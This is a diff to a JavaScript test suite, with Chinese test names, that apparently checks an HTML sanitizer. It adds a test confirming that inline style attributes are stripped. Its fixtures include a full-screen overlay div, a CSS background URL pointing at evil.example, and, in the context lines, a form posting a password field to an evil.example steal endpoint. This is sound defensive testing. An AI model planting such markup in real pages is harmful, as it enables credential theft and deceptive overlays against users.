@@ -71,6 +71,13 @@ test("javascript:、vbscript:、data: 連結不留網址（Markdown 語法與原
   ok(window.__x === undefined);
 });
 
+test("style 屬性被拿掉：網站的 CSP 不准行內樣式（任何元素都一樣）", () => {
+  const b = box('<p style="color:red">段落</p><div style="position:fixed;inset:0">蓋住</div><span style="background:url(https://evil.example/x)">字</span><table style="width:1px"><tr><td style="x:y">格</td></tr></table>');
+  eq(attrNames(b).filter((n) => n === "style"), [], "還有 style 屬性");
+  ok(b.textContent.includes("段落") && b.textContent.includes("蓋住") && b.textContent.includes("格"), "內容不見了");
+  ok(!/evil\.example/.test(b.innerHTML), "style 裡的網址還在");
+});
+
 test("表單元素被擋：form、input、button、textarea、select、label 裡的輸入", () => {
   const md = '<form action="https://evil.example/steal" method="post"><input name="pw" type="password"><textarea>t</textarea><select><option>1</option></select><button type="submit">送出</button></form>';
   const b = box(md);
